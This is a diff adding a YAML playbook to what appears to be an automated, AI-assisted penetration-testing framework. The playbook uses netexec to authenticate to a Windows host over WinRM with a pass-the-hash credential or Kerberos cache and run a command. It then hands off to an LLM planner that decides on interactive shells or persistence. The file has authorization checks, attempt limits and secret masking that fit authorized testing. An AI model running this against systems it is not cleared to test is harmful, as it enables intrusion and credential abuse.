@@ -1,0 +1,98 @@
+id: ad-winrm-exec
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Bounded WinRM command proof against authorized {host} with netexec. The credential is supplied only as the 0600 handle {hash_file} or the Kerberos cache handle {ccache_path}; the hash is read into a variable and never echoed. netexec runs one short `whoami /groups` command per attempt, at most two attempts with a delay and a repeated-failure stop, and the output is masked. A successful proof is a foothold lead; interactive shells, persistence and credential reuse are planner decisions."
+vars:
+  - username
+  - domain
+  - hash_file
+  - ccache_path
+noise: 4
+entry: low-priv-creds
+produces:
+  - foothold
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - credential-handle-present
+  - winrm-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash nxc netexec nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v nxc >/dev/null 2>&1 && ! command -v netexec >/dev/null 2>&1; then
+          echo "skip=ad-winrm-exec missing=netexec"
+          exit 0
+        fi
+      guard_tools: "bash nxc netexec nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        if { [ -z "{ccache_path}" ] || [ ! -r "{ccache_path}" ]; } && [ ! -r "{hash_file}" ]; then
+          echo "credential_handle=absent winrm=skipped"
+          exit 0
+        fi
+        nx=""
+        for c in nxc netexec; do
+          command -v "$c" >/dev/null 2>&1 && { nx=$c; break; }
+        done
+        [ -n "$nx" ] || { echo "netexec=absent winrm=skipped"; exit 0; }
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=3
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          if [ -n "{ccache_path}" ] && [ -r "{ccache_path}" ]; then
+            out=$(KRB5CCNAME="{ccache_path}" timeout 60 "$nx" winrm "{host}" -k --use-kcache -u "{username}" -x 'whoami /groups' 2>&1)
+          else
+            h=$(tr -d '\r\n' < "{hash_file}")
+            out=$(timeout 60 "$nx" winrm "{host}" -u "{username}" -d "{domain}" -H "$h" -x 'whoami /groups' 2>&1)
+          fi
+          printf '%s\n' "$out" | mask_secret | head -n 40
+          if printf '%s' "$out" | grep -qE 'Pwn3d!|NT AUTHORITY|BUILTIN|S-1-5-'; then
+            echo "winrm_exec=ok attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "winrm_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        echo "winrm_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 3
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 180
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the masked WinRM command proof for {host}. If winrm_exec=ok, decide whether a bounded interactive workflow or a persistence step is in scope; record the remote command execution as irreversible evidence and keep the credential handle out of context. If denied, decide whether a different handle is worth at most two more bounded attempts.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
